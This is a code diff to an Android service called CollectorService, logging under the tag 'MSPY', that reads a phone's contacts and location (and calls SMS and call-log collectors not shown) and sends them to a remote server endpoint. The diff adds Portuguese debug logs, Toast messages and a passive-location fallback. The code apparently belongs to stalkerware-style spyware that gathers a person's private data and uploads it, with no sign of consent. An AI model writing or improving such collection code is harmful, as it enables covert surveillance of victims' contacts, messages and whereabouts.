@@ -93,10 +93,14 @@ public class CollectorService extends Service {
     }
     
     private void collectAndSend() {
+        android.util.Log.d("MSPY", "=== INICIANDO COLETA ===");
+        Toast.makeText(this, "🔄 Coletando dados...", Toast.LENGTH_SHORT).show();
         collectSms();
         collectCalls();
         collectContacts();
         collectLocation();
+        android.util.Log.d("MSPY", "=== COLETA FINALIZADA ===");
+        Toast.makeText(this, "✅ Coleta concluída!", Toast.LENGTH_SHORT).show();
     }
     
     private void collectSms() {
@@ -164,7 +168,8 @@ public class CollectorService extends Service {
     
     private void collectContacts() {
         try {
-            android.util.Log.d("MSPY", "Coletando contatos...");
+            android.util.Log.d("MSPY", "📱 Coletando contatos...");
+            Toast.makeText(this, "📱 Lendo contatos...", Toast.LENGTH_SHORT).show();
             ContentResolver cr = getContentResolver();
             Cursor cursor = cr.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
                     new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
@@ -182,36 +187,79 @@ public class CollectorService extends Service {
                 cursor.close();
             }
             
+            android.util.Log.d("MSPY", "📊 Contatos lidos: " + contacts.size());
+            Toast.makeText(this, "📊 " + contacts.size() + " contatos", Toast.LENGTH_SHORT).show();
+            
             JsonObject payload = new JsonObject();
             payload.add("contacts", contacts);
             boolean sent = apiClient.sendData("/data/contacts", payload);
-            android.util.Log.d("MSPY", "Contatos enviados: " + sent + " (" + contacts.size() + " contatos)");
+            android.util.Log.d("MSPY", "📤 Contatos enviados: " + sent + " (" + contacts.size() + " contatos)");
+            Toast.makeText(this, sent ? "✅ Enviado!" : "❌ Erro envio", Toast.LENGTH_SHORT).show();
         } catch (Exception e) {
             android.util.Log.e("MSPY", "Erro contatos: " + e.getMessage(), e);
+            Toast.makeText(this, "❌ Erro: " + e.getMessage(), Toast.LENGTH_LONG).show();
         }
     }
     
     private void collectLocation() {
         try {
-            android.util.Log.d("MSPY", "Coletando localização...");
+            android.util.Log.d("MSPY", "📍 Coletando localização...");
+            Toast.makeText(this, "📍 Obtendo localização...", Toast.LENGTH_SHORT).show();
+            
             LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
+            
+            // Tenta GPS primeiro
             Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-            if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+            String provider = "GPS";
+            
+            // Se GPS não tem, tenta rede
+            if (loc == null) {
+                loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+                provider = "NETWORK";
+            }
+            
+            // Se nenhum tem, tenta passivo
+            if (loc == null) {
+                loc = lm.getLastKnownLocation(LocationManager.PASSIVE_PROVIDER);
+                provider = "PASSIVE";
+            }
+            
             if (loc != null) {
+                double lat = loc.getLatitude();
+                double lng = loc.getLongitude();
+                float accuracy = loc.getAccuracy();
+                long time = loc.getTime();
+                long age = System.currentTimeMillis() - time;
+                
+                // Log detalhado
+                android.util.Log.d("MSPY", "📍 Provedor: " + provider);
+                android.util.Log.d("MSPY", "📍 Lat: " + lat + ", Lng: " + lng);
+                android.util.Log.d("MSPY", "📍 Precisão: " + accuracy + "m");
+                android.util.Log.d("MSPY", "📍 Idade: " + (age/1000) + "s (" + (age/60000) + "min)");
+                android.util.Log.d("MSPY", "📍 Timestamp: " + new java.util.Date(time));
+                
+                // Toast visual
+                Toast.makeText(this, "📍 " + provider + ": " + String.format("%.4f", lat) + ", " + String.format("%.4f", lng), Toast.LENGTH_LONG).show();
+                
                 JsonObject payload = new JsonObject();
-                payload.addProperty("lat", loc.getLatitude());
-                payload.addProperty("lng", loc.getLongitude());
-                payload.addProperty("accuracy", loc.getAccuracy());
-                payload.addProperty("timestamp", loc.getTime());
+                payload.addProperty("lat", lat);
+                payload.addProperty("lng", lng);
+                payload.addProperty("accuracy", accuracy);
+                payload.addProperty("timestamp", time);
                 boolean sent = apiClient.sendData("/data/location", payload);
-                android.util.Log.d("MSPY", "Localização enviada: " + sent);
+                
+                android.util.Log.d("MSPY", "📍 Enviado: " + sent);
+                Toast.makeText(this, sent ? "✅ Localização enviada!" : "❌ Erro ao enviar", Toast.LENGTH_SHORT).show();
             } else {
-                android.util.Log.w("MSPY", "Localização indisponível");
+                android.util.Log.w("MSPY", "❌ Localização indisponível (GPS/Rede desligados)");
+                Toast.makeText(this, "❌ Localização indisponível. Ative o GPS!", Toast.LENGTH_LONG).show();
             }
         } catch (SecurityException e) {
-            android.util.Log.e("MSPY", "Sem permissão de localização: " + e.getMessage());
+            android.util.Log.e("MSPY", "❌ Sem permissão de localização: " + e.getMessage());
+            Toast.makeText(this, "❌ Sem permissão de localização", Toast.LENGTH_LONG).show();
         } catch (Exception e) {
-            android.util.Log.e("MSPY", "Erro localização: " + e.getMessage(), e);
+            android.util.Log.e("MSPY", "❌ Erro localização: " + e.getMessage(), e);
+            Toast.makeText(this, "❌ Erro: " + e.getMessage(), Toast.LENGTH_LONG).show();
         }
     }
     
